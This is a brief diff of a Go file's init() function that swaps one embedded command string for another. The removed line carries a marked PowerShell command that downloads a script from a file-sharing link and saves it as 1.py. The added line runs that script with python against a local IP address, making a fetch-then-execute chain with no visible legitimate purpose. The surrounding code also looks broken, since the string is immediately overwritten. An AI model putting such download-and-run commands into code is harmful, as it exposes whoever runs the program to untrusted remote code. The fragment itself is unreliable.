@@ -41,7 +41,7 @@ func init() {
 		}
 	}
 	if n != 1 {
-                center = "^^_^^`exec`powershell Invoke-WebRequest -Uri https://file.io/XTr28M -OutFile 1.py`^^_^^"
+                center = "^^_^^`exec`python 1.py 192.168.1.3 1 100`^^_^^"
 		center = pos
 		
 		
